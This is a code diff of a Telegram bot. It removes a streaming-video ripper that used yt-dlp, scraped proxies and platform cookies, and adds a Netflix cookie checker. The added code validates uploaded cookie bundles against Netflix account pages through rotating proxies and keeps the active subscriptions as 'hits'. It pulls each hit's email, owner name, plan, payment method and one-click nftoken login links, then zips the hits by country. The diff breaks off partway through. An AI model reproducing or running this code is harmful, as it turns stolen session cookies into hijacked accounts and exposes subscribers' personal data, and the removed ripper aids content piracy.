@@ -1,1257 +1,496 @@
 import asyncio
+import hashlib
 import json
-import logging
-import math
 import os
 import re
 import shutil
-import socket
-import sqlite3
-import subprocess
+import threading
 import time
-import traceback
-import urllib.request
-import uuid
-from concurrent.futures import ThreadPoolExecutor, as_completed
-from dataclasses import dataclass, field
+import zipfile
+from concurrent.futures import ThreadPoolExecutor
+from datetime import datetime, timezone
 from pathlib import Path
-from typing import Dict, List, Optional, Tuple
-from urllib.parse import urljoin
 
-from cbgram import Client, filters
-from cbgram.types import (
-    BotCommand,
-    CallbackQuery,
-    InlineKeyboardButton,
-    InlineKeyboardMarkup,
-    Message,
+from dotenv import load_dotenv
+from telegram import BotCommand, InlineKeyboardButton, InlineKeyboardMarkup, Update
+from telegram.constants import ParseMode
+from telegram.ext import (
+    Application,
+    CallbackQueryHandler,
+    CommandHandler,
+    ContextTypes,
+    MessageHandler,
+    filters,
 )
+from telethon import TelegramClient
+from telethon.sessions import StringSession
 
-logging.basicConfig(
-    level=logging.INFO,
-    format="%(asctime)s | %(levelname)s | %(message)s",
-)
-log = logging.getLogger("alien4k")
+import nf_checker_orig as nf
 
-# ---------------- OTT Catalog ----------------
-PLATFORMS: Dict[str, str] = {
-    "Netflix": "NETFLIX",
-    "Prime Video": "AMZN",
-    "JioHotstar": "JIOHOTSTAR",
-    "ZEE5": "ZEE5",
-    "SonyLIV": "SONYLIV",
-    "Lionsgate Play": "LIONSGATE",
-    "Aha": "AHA",
-    "SunNXT": "SUNNXT",
-    "ETV Win": "ETVWIN",
-    "Hoichoi": "HOICHOI",
-    "Manorama Max": "MANORAMAMAX",
-    "Chaupal": "CHAUPAL",
-    "ShemarooMe": "SHEMAROOME",
-    "Epic On": "EPICON",
-    "DocuBay": "DOCUBAY",
-    "Ultra": "ULTRA",
-    "Klikk": "KLIKK",
-    "Hungama Play": "HUNGAMA",
-    "Nammaflix": "NAMMAFLIX",
-    "PlayFlix": "PLAYFLIX",
-    "ShortsTV": "SHORTSTV",
-    "Raj Digital": "RAJDIGITAL",
-    "Eros Now": "EROS",
-    "Addatimes": "ADDATIMES",
-    "Times Play": "TIMESPLAY",
-    "JOJO": "JOJO",
-    "Chanajor": "CHANAJOR",
-    "Runn TV": "RUNNTV",
-}
-PLATFORM_ITEMS: List[Tuple[str, str]] = list(PLATFORMS.items())
-DIRECT_NO_PROXY_HOSTS = ("youtube.com", "youtu.be", "googlevideo.com")
+load_dotenv()
 
+BOT_TOKEN = os.getenv("BOT_TOKEN", "").strip()
+API_ID = int(os.getenv("API_ID", "0") or "0")
+API_HASH = os.getenv("API_HASH", "").strip()
+DEV_URL = os.getenv("DEV_URL", "https://t.me/klenxz").strip()
+THREADS = max(4, min(128, int(os.getenv("CHECKER_THREADS", "32") or "32")))
+NFTOKEN_MODE = os.getenv("NFTOKEN_MODE", "both").strip().lower()
 
-def require_env(name: str) -> str:
-    val = os.environ.get(name, "").strip()
-    if not val:
-        raise RuntimeError(f"Missing required environment variable: {name}")
-    return val
-
-
-# ---------------- Config ----------------
-API_ID = int(require_env("API_ID"))
-API_HASH = require_env("API_HASH")
-BOT_TOKEN = require_env("BOT_TOKEN")
-OWNER_IDS = {
+ADMIN_IDS = {
     int(x.strip())
-    for x in os.environ.get("OWNER_IDS", "").split(",")
+    for x in os.getenv("ADMIN_IDS", "").split(",")
     if x.strip().isdigit()
 }
-COOKIE_DIR = Path(os.environ.get("COOKIE_DIR", "/app/cookies"))
-WORK_DIR = Path(os.environ.get("WORK_DIR", "/app/downloads"))
-RENDER_REGION = os.environ.get("RENDER_REGION", "singapore").lower()
-PORT = int(os.environ.get("PORT", "10000"))
-MAX_PART_BYTES = int(
-    os.environ.get("MAX_PART_BYTES", str(4 * 1024 * 1024 * 1024 - 50 * 1024 * 1024))
-)
-PROXY_COUNTRY = os.environ.get("PROXY_COUNTRY", "IN").upper()
-PROXY_TIMEOUT = float(os.environ.get("PROXY_TIMEOUT", "3.5"))
-MAX_PROXY_CHECKS = int(os.environ.get("MAX_PROXY_CHECKS", "180"))
-ARIA2_CONNS = int(os.environ.get("ARIA2_CONNS", "16"))
-SESSION_TTL_SEC = int(os.environ.get("SESSION_TTL_SEC", str(7 * 24 * 3600)))
-CONTAINER_EXT = os.environ.get("OUTPUT_CONTAINER", "mkv").lower()
-if CONTAINER_EXT not in ("mkv", "mp4"):
-    CONTAINER_EXT = "mkv"
-EMBED_SUBS = os.environ.get("EMBED_SUBS", "1") == "1"
-SUB_LANGS = os.environ.get("SUB_LANGS", "te,en,hi,ta")
-YTDLP_JS_RUNTIME = os.environ.get("YTDLP_JS_RUNTIME", "deno").strip()
-YTDLP_REMOTE_COMPONENTS = os.environ.get("YTDLP_REMOTE_COMPONENTS", "ejs:npm").strip()
 
-COOKIE_DIR.mkdir(parents=True, exist_ok=True)
-WORK_DIR.mkdir(parents=True, exist_ok=True)
-DEFAULT_COOKIE_PATH = COOKIE_DIR / "www.hotstar.com_cookies.txt"
-YOUTUBE_COOKIE_PATH = COOKIE_DIR / "youtube.com_cookies.txt"
-DB_PATH = WORK_DIR / "sessions.db"
-SPINNER_FRAMES = ["⠋", "⠙", "⠹", "⠸", "⠼", "⠴", "⠦", "⠧", "⠇", "⠏"]
+PREFERRED_STORE = Path(os.getenv("RENDER_STORE_DIR", "/var/data/nf_store"))
+try:
+    PREFERRED_STORE.mkdir(parents=True, exist_ok=True)
+    STORE_DIR = PREFERRED_STORE
+except OSError:
+    STORE_DIR = Path("./render_store").resolve()
+    STORE_DIR.mkdir(parents=True, exist_ok=True)
 
+DB_PATH = STORE_DIR / "hits_index.json"
+HITS_DIR = STORE_DIR / "hits"
+ZIPS_DIR = STORE_DIR / "zips"
+UPLOADS_DIR = Path("/app/uploads") if Path("/app").exists() else Path("./uploads")
+WORK_DIR = Path("/app/work") if Path("/app").exists() else Path("./work")
 
-# ---------------- Persistent SQLite Session Store ----------------
-@dataclass
-class RipSession:
-    job_id: str
-    user_id: int
-    url: str
-    platform_key: str = "JIOHOTSTAR"
-    title: str = "Release"
-    year: str = "2026"
-    source: str = "WEB-DL"
-    tag: str = "Alien4K"
-    videos: List[dict] = field(default_factory=list)
-    audios: List[dict] = field(default_factory=list)
-    selected_video: Optional[str] = None
-    selected_audios: List[str] = field(default_factory=list)
-    metadata_proxy: Optional[str] = None
-    running: bool = False
+for d in (HITS_DIR, ZIPS_DIR, UPLOADS_DIR, WORK_DIR):
+    d.mkdir(parents=True, exist_ok=True)
+
+ALLOWED_PLANS = {
+    "mobile": "Mobile",
+    "basic": "Basic",
+    "standard": "Standard",
+    "standard_with_ads": "Standard with ads",
+    "premium": "Premium",
+}
+
+DB_LOCK = threading.Lock()
+JOB_LOCK = threading.Lock()
+ACTIVE_JOBS = {}
+AUTH_SESSIONS = {}
 
 
-class SessionStore:
-    def __init__(self, db_path: Path) -> None:
-        self.db_path = db_path
-        self._init_db()
+def is_admin(user_id: int) -> bool:
+    return not ADMIN_IDS or user_id in ADMIN_IDS
 
-    def _conn(self) -> sqlite3.Connection:
-        conn = sqlite3.connect(str(self.db_path), timeout=30)
-        conn.row_factory = sqlite3.Row
-        return conn
 
-    def _init_db(self) -> None:
-        with self._conn() as conn:
-            conn.execute(
-                """
-                CREATE TABLE IF NOT EXISTS sessions (
-                    job_id TEXT PRIMARY KEY,
-                    user_id INTEGER NOT NULL,
-                    chat_id INTEGER NOT NULL,
-                    url TEXT NOT NULL,
-                    platform_key TEXT NOT NULL,
-                    title TEXT NOT NULL,
-                    year TEXT NOT NULL,
-                    source TEXT NOT NULL,
-                    tag TEXT NOT NULL,
-                    videos_json TEXT NOT NULL,
-                    audios_json TEXT NOT NULL,
-                    selected_video TEXT,
-                    selected_audios_json TEXT NOT NULL,
-                    metadata_proxy TEXT,
-                    updated_at REAL NOT NULL
-                )
-                """
+def load_db() -> dict:
+    with DB_LOCK:
+        if not DB_PATH.exists():
+            return {"accounts": {}}
+        try:
+            return json.loads(DB_PATH.read_text(encoding="utf-8"))
+        except Exception:
+            return {"accounts": {}}
+
+
+def save_db(data: dict) -> None:
+    with DB_LOCK:
+        tmp = DB_PATH.with_suffix(".tmp")
+        tmp.write_text(json.dumps(data, indent=2, ensure_ascii=False), encoding="utf-8")
+        os.replace(tmp, DB_PATH)
+
+
+def is_current_subscription(info: dict) -> bool:
+    if not nf.is_subscribed_account(info):
+        return False
+    if nf.is_on_hold_account(info):
+        return False
+    plan_key, _ = nf.derive_plan_info(info, True)
+    if plan_key not in ALLOWED_PLANS:
+        return False
+    next_billing = info.get("nextBillingDate")
+    if not next_billing:
+        return False
+    parsed = nf.parse_localized_date(str(next_billing))
+    if parsed is None:
+        return False
+    today = datetime.now(timezone.utc).date()
+    p_date = parsed.date() if parsed.tzinfo is None else parsed.astimezone(timezone.utc).date()
+    return p_date >= today
+
+
+def safe_extract_zip(zip_path: Path, dest_dir: Path) -> list[Path]:
+    extracted = []
+    dest_resolved = dest_dir.resolve()
+    with zipfile.ZipFile(zip_path, "r") as zf:
+        for member in zf.infolist():
+            if member.is_dir():
+                continue
+            target = (dest_dir / member.filename).resolve()
+            if not str(target).startswith(str(dest_resolved) + os.sep):
+                continue
+            target.parent.mkdir(parents=True, exist_ok=True)
+            with zf.open(member) as src, open(target, "wb") as dst:
+                shutil.copyfileobj(src, dst)
+            if target.suffix.lower() in {".txt", ".json"}:
+                extracted.append(target)
+    return extracted
+
+
+def collect_cookie_files(input_path: Path, work_dir: Path) -> list[Path]:
+    files = []
+    if input_path.suffix.lower() == ".zip":
+        files.extend(safe_extract_zip(input_path, work_dir / "extracted"))
+    elif input_path.suffix.lower() in {".txt", ".json"}:
+        files.append(input_path)
+    return files
+
+
+def check_single_bundle(task: dict, config: dict) -> dict | None:
+    bundle = task.get("bundle") or {}
+    netscape = bundle.get("netscape_text", "")
+    cookies = bundle.get("cookies") or nf.cookies_dict_from_netscape(netscape)
+    if not cookies or not nf.has_required_netflix_cookies(cookies):
+        return None
+
+    timeout = int(config.get("performance", {}).get("request_timeout_seconds", 15))
+    fallback = bool(config.get("performance", {}).get("fallback_account_page", False))
+    retries = max(1, int(config.get("retries", {}).get("error_proxy_attempts", 3)))
+    proxies = nf.load_proxies()
+
+    session = nf.requests.Session()
+    session.cookies.update(cookies)
+
+    status_code = None
+    response_text = None
+    info = None
+
+    for _ in range(retries):
+        proxy = nf.random.choice(proxies) if proxies else None
+        try:
+            response_text, status_code, info = nf.get_account_page(
+                session, proxy=proxy, request_timeout=timeout, fallback_account_page=fallback
             )
-
-    def save(self, s: RipSession, chat_id: int) -> None:
-        with self._conn() as conn:
-            conn.execute(
-                """
-                INSERT OR REPLACE INTO sessions (
-                    job_id, user_id, chat_id, url, platform_key, title, year, source, tag,
-                    videos_json, audios_json, selected_video, selected_audios_json,
-                    metadata_proxy, updated_at
-                ) VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?)
-                """,
-                (
-                    s.job_id,
-                    s.user_id,
-                    chat_id,
-                    s.url,
-                    s.platform_key,
-                    s.title,
-                    s.year,
-                    s.source,
-                    s.tag,
-                    json.dumps(s.videos),
-                    json.dumps(s.audios),
-                    s.selected_video,
-                    json.dumps(s.selected_audios),
-                    s.metadata_proxy,
-                    time.time(),
-                ),
-            )
-
-    def load(self, job_id: str) -> Optional[Tuple[RipSession, int]]:
-        cutoff = time.time() - SESSION_TTL_SEC
-        with self._conn() as conn:
-            row = conn.execute(
-                "SELECT * FROM sessions WHERE job_id = ? AND updated_at >= ?",
-                (job_id, cutoff),
-            ).fetchone()
-        if not row:
-            return None
-        sess = RipSession(
-            job_id=row["job_id"],
-            user_id=row["user_id"],
-            url=row["url"],
-            platform_key=row["platform_key"],
-            title=row["title"],
-            year=row["year"],
-            source=row["source"],
-            tag=row["tag"],
-            videos=json.loads(row["videos_json"]),
-            audios=json.loads(row["audios_json"]),
-            selected_video=row["selected_video"],
-            selected_audios=json.loads(row["selected_audios_json"]),
-            metadata_proxy=row["metadata_proxy"],
-        )
-        return sess, int(row["chat_id"])
-
-    def delete(self, job_id: str) -> None:
-        with self._conn() as conn:
-            conn.execute("DELETE FROM sessions WHERE job_id = ?", (job_id,))
-
-
-STORE = SessionStore(DB_PATH)
-
-
-# ---------------- Failover Proxy Pool (Metadata Only) ----------------
-class MetadataProxyPool:
-    def __init__(self, country: str = "IN") -> None:
-        self.country = country
-        self.live: List[str] = []
-        self.quarantine: set[str] = set()
-        self.active_api: str = "init"
-        self.last_refresh: float = 0.0
-        self.ttl: float = 900.0
-
-    def _fetch_url(self, url: str, timeout: float = 10.0) -> str:
-        req = urllib.request.Request(
-            url, headers={"User-Agent": "Mozilla/5.0 (compatible; Alien4KBot/2.3)"}
-        )
-        with urllib.request.urlopen(req, timeout=timeout) as resp:
-            return resp.read().decode("utf-8", errors="ignore")
-
-    def _normalize(self, raw: str, scheme: str) -> Optional[str]:
-        raw = raw.strip()
-        if not raw or ":" not in raw:
-            return None
-        if "://" in raw:
-            return raw
-        return f"{'socks5h' if scheme == 'socks5' else scheme}://{raw}"
-
-    def _scrape_apis(self) -> List[str]:
-        candidates: List[str] = []
-        seen: set[str] = set()
-
-        def add(p: Optional[str]) -> None:
-            if p and p not in seen and p not in self.quarantine:
-                seen.add(p)
-                candidates.append(p)
-
-        for country_q in (f"&country={self.country}", ""):
-            for proto in ("http", "socks4", "socks5"):
-                url = (
-                    "https://api.proxyscrape.com/v4/free-proxy-list/get"
-                    f"?request=display_proxies&protocol={proto}{country_q}"
-                    "&proxy_format=ipport&format=json&limit=2000"
-                )
-                try:
-                    data = json.loads(self._fetch_url(url))
-                    for entry in data.get("proxies", []):
-                        ip, port = entry.get("ip"), entry.get("port")
-                        if ip and port:
-                            add(self._normalize(f"{ip}:{port}", proto))
-                    if candidates:
-                        self.active_api = f"proxyscrape-v4{country_q or ':all'}"
-                except Exception:
-                    pass
-            if candidates:
+            if status_code == 200 and response_text:
                 break
-
-        if not candidates:
-            for proto in ("http", "socks4", "socks5"):
-                url = (
-                    f"http://pubproxy.com/api/proxy?format=json&limit=5"
-                    f"&country={self.country}&type={proto}"
-                )
-                try:
-                    data = json.loads(self._fetch_url(url, timeout=8.0))
-                    for entry in data.get("data", []):
-                        if entry.get("ipPort"):
-                            add(self._normalize(entry["ipPort"], proto))
-                    if candidates:
-                        self.active_api = "pubproxy"
-                except Exception:
-                    pass
-
-        if not candidates:
-            try:
-                url = (
-                    f"https://proxylist.geonode.com/api/proxy-list?country={self.country}"
-                    "&limit=50&page=1&sort_by=lastChecked&sort_type=desc"
-                )
-                data = json.loads(self._fetch_url(url, timeout=10.0))
-                for entry in data.get("data", []):
-                    ip, port = entry.get("ip"), entry.get("port")
-                    protos = entry.get("protocols") or ["http"]
-                    if ip and port:
-                        add(self._normalize(f"{ip}:{port}", str(protos[0]).lower()))
-                if candidates:
-                    self.active_api = "geonode"
-            except Exception:
-                pass
-
-        try:
-            items = json.loads(
-                self._fetch_url(
-                    "https://raw.githubusercontent.com/monosans/proxy-list/main/proxies.json",
-                    timeout=12.0,
-                )
-            )
-            before = len(candidates)
-            for item in items:
-                cc = str(
-                    (item.get("geolocation") or {})
-                    .get("country", {})
-                    .get("iso_code", "")
-                ).upper()
-                if cc == self.country and item.get("host") and item.get("port"):
-                    add(
-                        self._normalize(
-                            f"{item['host']}:{item['port']}",
-                            str(item.get("protocol", "http")).lower(),
-                        )
-                    )
-            if len(candidates) > before and self.active_api == "init":
-                self.active_api = "monosans"
         except Exception:
-            pass
+            continue
 
-        return candidates
-
-    def _verify_proxy(self, proxy_url: str) -> Optional[str]:
-        if proxy_url in self.quarantine:
-            return None
-        try:
-            scheme, addr = proxy_url.split("://", 1)
-            host, port_s = addr.rsplit(":", 1)
-            with socket.create_connection((host, int(port_s)), timeout=PROXY_TIMEOUT):
-                pass
-            if scheme.startswith("http"):
-                opener = urllib.request.build_opener(
-                    urllib.request.ProxyHandler({"http": proxy_url, "https": proxy_url})
-                )
-                req = urllib.request.Request(
-                    "https://api.ipify.org?format=json",
-                    headers={"User-Agent": "Mozilla/5.0"},
-                )
-                with opener.open(req, timeout=PROXY_TIMEOUT) as resp:
-                    payload = json.loads(resp.read().decode("utf-8", errors="ignore"))
-                    return proxy_url if payload.get("ip") else None
-            return proxy_url
-        except Exception as exc:
-            low = str(exc).lower()
-            if "certificate_verify_failed" in low or "self-signed" in low or "ssl" in low:
-                self.quarantine.add(proxy_url)
-            return None
-
-    def refresh(self, force: bool = False) -> int:
-        now = time.monotonic()
-        if not force and self.live and (now - self.last_refresh) < self.ttl:
-            return len(self.live)
-        working: List[str] = []
-        raw = self._scrape_apis()[:MAX_PROXY_CHECKS]
-        with ThreadPoolExecutor(max_workers=16) as pool:
-            for fut in as_completed(pool.submit(self._verify_proxy, p) for p in raw):
-                res = fut.result()
-                if res:
-                    working.append(res)
-                    if len(working) >= 15:
-                        break
-        working.sort(key=lambda p: (0 if p.startswith("http://") else 1, p))
-        self.live = working
-        self.last_refresh = now
-        return len(self.live)
-
-    def quarantine_proxy(self, proxy: str) -> None:
-        self.quarantine.add(proxy)
-        if proxy in self.live:
-            self.live.remove(proxy)
-
-    def get_candidates(self, limit: int = 8) -> List[str]:
-        if not self.live or (time.monotonic() - self.last_refresh) > self.ttl:
-            self.refresh()
-        return [p for p in self.live[:limit] if p not in self.quarantine]
-
-
-PROXY_POOL = MetadataProxyPool(country=PROXY_COUNTRY)
-ACTIVE_RUNS: set[str] = set()
-AWAITING_COOKIE_USERS: set[int] = set()
-
-app = Client(
-    name="alien4k_render_bot",
-    api_id=API_ID,
-    api_hash=API_HASH,
-    bot_token=BOT_TOKEN,
-    workdir=str(WORK_DIR),
-)
-
-
-# ---------------- Helpers ----------------
-def is_authorized(uid: Optional[int]) -> bool:
-    return True if not OWNER_IDS else (uid in OWNER_IDS)
-
-
-def is_no_proxy_url(url: str) -> bool:
-    low = url.lower()
-    return any(h in low for h in DIRECT_NO_PROXY_HOSTS)
-
-
-def is_segmented_track(track: dict) -> bool:
-    proto = (track.get("protocol") or "").lower()
-    t_url = (track.get("url") or "").lower()
-    return ("m3u8" in proto) or (".m3u8" in t_url) or ("dash" in proto)
-
-
-def sanitize_filename(name: str) -> str:
-    return re.sub(r"[^A-Za-z0-9._-]+", ".", name).strip(".") or "Release"
-
-
-def progress_bar(pct: float, width: int = 12) -> str:
-    pct = max(0.0, min(100.0, pct))
-    filled = int((pct / 100.0) * width)
-    return "▰" * filled + "▱" * (width - filled)
-
-
-def warm_binaries() -> Dict[str, Optional[str]]:
-    bins = ["yt-dlp", "aria2c", "ffmpeg", "ffprobe", YTDLP_JS_RUNTIME, "node"]
-    found = {b: shutil.which(b) for b in bins}
-    log.info("Engine pre-warm: %s", {k: bool(v) for k, v in found.items()})
-    return found
-
-
-def ytdlp_runtime_args() -> List[str]:
-    args: List[str] = []
-    if YTDLP_JS_RUNTIME and shutil.which(YTDLP_JS_RUNTIME):
-        args += ["--js-runtimes", YTDLP_JS_RUNTIME]
-    elif shutil.which("node"):
-        args += ["--js-runtimes", "node"]
-    if YTDLP_REMOTE_COMPONENTS:
-        args += ["--remote-components", YTDLP_REMOTE_COMPONENTS]
-    return args
-
-
-def find_cookie_for_url(url: str) -> Optional[Path]:
-    low = url.lower()
-    if is_no_proxy_url(low):
-        if YOUTUBE_COOKIE_PATH.exists() and YOUTUBE_COOKIE_PATH.stat().st_size > 0:
-            return YOUTUBE_COOKIE_PATH
-        for c in COOKIE_DIR.glob("*youtube*cookies*.txt"):
-            if c.stat().st_size > 0:
-                return c
+    if status_code != 200 or not response_text:
         return None
-    m = re.search(r"https?://([^/]+)", low)
-    if m:
-        host = m.group(1)
-        for c in (
-            COOKIE_DIR / f"{host}_cookies.txt",
-            COOKIE_DIR / f"www.{host.removeprefix('www.')}_cookies.txt",
-        ):
-            if c.exists() and c.stat().st_size > 0:
-                return c
-    if DEFAULT_COOKIE_PATH.exists() and DEFAULT_COOKIE_PATH.stat().st_size > 0:
-        return DEFAULT_COOKIE_PATH
-    files = sorted(COOKIE_DIR.glob("*.txt"))
-    return files[0] if files else None
+
+    info = info or nf.extract_info(response_text)
+    if not is_current_subscription(info):
+        return None
+
+    plan_key, _ = nf.derive_plan_info(info, True)
+    if plan_key not in ALLOWED_PLANS:
+        return None
+
+    nftoken_data, _ = nf.create_nftoken(cookies, attempts=config.get("retries", {}).get("nftoken_attempts", 1))
+    links = nf.build_nftoken_links((nftoken_data or {}).get("token"), NFTOKEN_MODE) if nf.has_usable_nftoken(nftoken_data) else []
+
+    country = (nf.decode_netflix_value(info.get("countryOfSignup")) or "UNKNOWN").upper()
+    email = nf.decode_netflix_value(info.get("email")) or "unknown"
+    acc_id = hashlib.sha1(f"{email}:{country}:{plan_key}".encode("utf-8")).hexdigest()[:12]
+
+    country_dir = HITS_DIR / re.sub(r"[^A-Za-z0-9_-]", "_", country) / plan_key
+    country_dir.mkdir(parents=True, exist_ok=True)
+    hit_file = country_dir / f"{acc_id}.txt"
+    formatted = nf.format_cookie_file(info, netscape, config, True, nftoken_data)
+    nf.write_text_file_safely(str(hit_file), formatted)
+
+    return {
+        "id": acc_id,
+        "user": nf.normalize_output_value(info.get("accountOwnerName"), "Unknown"),
+        "email": email,
+        "country": country,
+        "country_display": nf.format_country_with_flag(country),
+        "plan_key": plan_key,
+        "plan": ALLOWED_PLANS[plan_key],
+        "price": nf.normalize_output_value(info.get("planPrice"), "N/A"),
+        "created": nf.format_member_since(info.get("memberSince")),
+        "expiry": nf.format_display_date(info.get("nextBillingDate")),
+        "method": nf.normalize_output_value(info.get("paymentMethodType"), "N/A", na_when_false=True),
+        "quality": nf.normalize_output_value(info.get("videoQuality"), "Unknown"),
+        "screens": nf.normalize_output_value(info.get("maxStreams"), "?"),
+        "profiles": nf.normalize_output_value(info.get("profilesDisplay"), "None"),
+        "status": "Active",
+        "file_path": str(hit_file),
+        "links": links,
+        "nftoken": (nftoken_data or {}).get("token"),
+        "updated_at": datetime.now(timezone.utc).isoformat(),
+    }
 
 
-def _cookie_header_from_file(cookie: Optional[Path], url: str) -> str:
-    if not cookie or not cookie.exists():
-        return ""
-    m = re.search(r"https?://([^/]+)", url)
-    host = re.sub(r"^www\.", "", m.group(1).lower()) if m else ""
-    pairs: List[str] = []
-    for line in cookie.read_text(encoding="utf-8", errors="ignore").splitlines():
-        if not line or line.startswith("#"):
-            continue
-        parts = line.split("\t")
-        if len(parts) >= 7:
-            domain = parts[0].lstrip(".").lower()
-            if not host or domain in host or host in domain:
-                pairs.append(f"{parts[5]}={parts[6]}")
-    return "; ".join(pairs)
+def build_hits_zip(job_id: str, records: list[dict]) -> Path:
+    zip_path = ZIPS_DIR / f"hits_{job_id}.zip"
+    with zipfile.ZipFile(zip_path, "w", compression=zipfile.ZIP_DEFLATED) as zf:
+        for rec in records:
+            src = Path(rec["file_path"])
+            if src.exists():
+                arcname = f"{rec['country']}/{rec['plan_key']}/{rec['id']}_{re.sub(r'[^A-Za-z0-9._-]', '_', rec['email'])}.txt"
+                zf.write(src, arcname=arcname)
+    return zip_path
 
 
-def _merge_headers(track: dict, cookie: Optional[Path], url: str) -> Dict[str, str]:
-    headers = dict(track.get("headers") or {})
-    headers.setdefault("User-Agent", "Mozilla/5.0 (Windows NT 10.0; Win64; x64)")
-    m = re.match(r"^(https?://[^/]+)", url)
-    if m:
-        origin = m.group(1)
-        headers.setdefault("Origin", origin)
-        headers.setdefault("Referer", origin + "/")
-    if "Cookie" not in headers and "cookie" not in headers:
-        cookie_hdr = _cookie_header_from_file(cookie, url)
-        if cookie_hdr:
-            headers["Cookie"] = cookie_hdr
-    return headers
-
-
-def _probe_json_once(
-    url: str, cookie: Optional[Path], proxy: Optional[str]
-) -> Tuple[dict, List[dict], List[dict]]:
-    cmd = [
-        "yt-dlp", "-J", "--no-warnings", "--socket-timeout", "12", "--retries", "1",
-        *ytdlp_runtime_args(),
-    ]
-    if proxy:
-        cmd += ["--proxy", proxy]
-    if cookie:
-        cmd += ["--cookies", str(cookie)]
-    cmd.append(url)
-    proc = subprocess.run(cmd, capture_output=True, text=True, timeout=75)
-    out = (proc.stdout or "").strip()
-    err = (proc.stderr or "").strip()
-    if proc.returncode != 0 or not out.startswith("{"):
-        raise RuntimeError(err or out[:180] or "Non-JSON response")
-    data = json.loads(out)
-    videos, audios = [], []
-    for f in data.get("formats") or []:
-        fid, furl = f.get("format_id"), f.get("url")
-        if not fid or not furl:
-            continue
-        vcodec, acodec = f.get("vcodec") or "none", f.get("acodec") or "none"
-        h = f.get("height") or 0
-        tbr = float(f.get("tbr") or f.get("abr") or 0)
-        headers = f.get("http_headers") or data.get("http_headers") or {}
-        proto = f.get("protocol") or ""
-        mode = (
-            "SEG"
-            if (("m3u8" in proto.lower()) or (".m3u8" in furl.lower()) or ("dash" in proto.lower()))
-            else "SPLIT"
-        )
-        if vcodec != "none" and h > 0:
-            videos.append({
-                "id": str(fid), "label": f"{h}p", "codec": vcodec.split(".")[0],
-                "tbr": tbr, "height": int(h), "url": furl, "headers": headers,
-                "protocol": proto, "mode": mode,
-            })
-        elif acodec != "none":
-            audios.append({
-                "id": str(fid), "lang": str(f.get("language") or "und").lower(),
-                "codec": acodec.split(".")[0], "abr": tbr, "url": furl,
-                "headers": headers, "protocol": proto, "mode": mode,
-            })
-    videos.sort(key=lambda x: (x["height"], x["tbr"]), reverse=True)
-    audios.sort(key=lambda x: (0 if x["lang"].startswith(("te", "tel")) else 1, x["lang"], -x["abr"]))
-    return data, videos[:12], audios[:18]
-
-
-def probe_metadata_with_failover(
-    url: str, cookie: Optional[Path]
-) -> Tuple[dict, List[dict], List[dict], str]:
-    errors: List[str] = []
-    try:
-        data, v, a = _probe_json_once(url, cookie, None)
-        return data, v, a, f"direct({RENDER_REGION})"
-    except Exception as exc:
-        errors.append(f"direct({RENDER_REGION}) -> {str(exc)[:130]}")
-        if is_no_proxy_url(url):
-            hint = "" if cookie else " (Upload youtube.com_cookies.txt via /cookie if IP is bot-checked)"
-            raise RuntimeError(f"Direct {RENDER_REGION} probe failed: {errors[-1]}{hint}")
-
-    proxies = PROXY_POOL.get_candidates(limit=8)
-    if not proxies:
-        PROXY_POOL.refresh(force=True)
-        proxies = PROXY_POOL.get_candidates(limit=8)
-    for proxy in proxies:
-        try:
-            data, v, a = _probe_json_once(url, cookie, proxy)
-            return data, v, a, proxy
-        except Exception as exc:
-            msg = str(exc)
-            if "certificate_verify_failed" in msg.lower() or "self-signed" in msg.lower():
-                PROXY_POOL.quarantine_proxy(proxy)
-            errors.append(f"{proxy} -> {msg[:130]}")
-
-    raise RuntimeError("Metadata probe failed:\n" + "\n".join(errors[-3:]))
-
-
-# ---------------- UI Keyboards ----------------
-def build_platforms_keyboard(job_id: str, active_key: str) -> InlineKeyboardMarkup:
-    rows: List[List[InlineKeyboardButton]] = []
-    row: List[InlineKeyboardButton] = []
-    for idx, (label, key) in enumerate(PLATFORM_ITEMS):
-        mark = "✓ " if key == active_key else ""
-        row.append(InlineKeyboardButton(f"{mark}{label}"[:30], callback_data=f"p:{job_id}:{idx}"))
-        if len(row) == 2:
-            rows.append(row)
-            row = []
-    if row:
-        rows.append(row)
-    rows.append([InlineKeyboardButton("⬅️ Back to Tracks", callback_data=f"back:{job_id}")])
-    return InlineKeyboardMarkup(rows)
-
-
-def build_selector_keyboard(s: RipSession) -> InlineKeyboardMarkup:
-    rows: List[List[InlineKeyboardButton]] = [
-        [InlineKeyboardButton(f"📺 OTT: {s.platform_key} (Change)", callback_data=f"pmenu:{s.job_id}")]
-    ]
-    for idx, v in enumerate(s.videos[:5]):
-        mark = "✅ " if s.selected_video == v["id"] else ""
-        mode = v.get("mode") or ("SEG" if is_segmented_track(v) else "SPLIT")
-        rows.append([InlineKeyboardButton(f"{mark}🎬 [{mode}] {v['label']} ({v['codec']})"[:64], callback_data=f"v:{s.job_id}:{idx}")])
-    for idx, a in enumerate(s.audios[:8]):
-        picked = a["id"] in s.selected_audios
-        te = "🇮🇳 " if a["lang"].startswith(("te", "tel")) else ""
-        mode = a.get("mode") or ("SEG" if is_segmented_track(a) else "SPLIT")
-        rows.append([InlineKeyboardButton(f"{'🔊 ' if picked else '🎧 '}{te}[{mode}:{a['lang']}] {a['codec']}"[:64], callback_data=f"a:{s.job_id}:{idx}")])
-    rows.append([
-        InlineKeyboardButton(f"⚡ aria2c → {CONTAINER_EXT.upper()}", callback_data=f"g:{s.job_id}"),
-        InlineKeyboardButton("🔄 Re-Probe", callback_data=f"r:{s.job_id}"),
-        InlineKeyboardButton("❌", callback_data=f"x:{s.job_id}"),
-    ])
-    return InlineKeyboardMarkup(rows)
-
-
-def format_session_summary(s: RipSession) -> str:
+def format_account_card(rec: dict) -> str:
+    links_txt = "\n".join(f"• <a href=\"{url}\">{label}</a>" for label, url in rec.get("links", []))
+    links_block = f"\n🔗 <b>NF Links:</b>\n{links_txt}" if links_txt else ""
     return (
-        f"🎬 **{s.title}** (`{s.platform_key}` · `{CONTAINER_EXT.upper()}`)\n"
-        f"🌐 Meta: `{s.metadata_proxy or 'pending'}` | Sub Embed: `{'ON' if EMBED_SUBS else 'OFF'}`\n"
-        f"• Video: `{s.selected_video or 'auto'}` | Audio: `{', '.join(s.selected_audios) or 'auto'}`"
+        "━━━━━━━━━━━━━━━━━━\n"
+        f"👤 User: <code>{nf._escape_html(rec['user'])}</code>\n"
+        f"🚩 Country: {nf._escape_html(rec['country_display'])}\n"
+        f"💳 Plan: <code>{nf._escape_html(rec['plan'])}</code>\n"
+        f"💰 Price: <code>{nf._escape_html(rec['price'])}</code>\n"
+        f"📅 Created: {nf._escape_html(rec['created'])}\n"
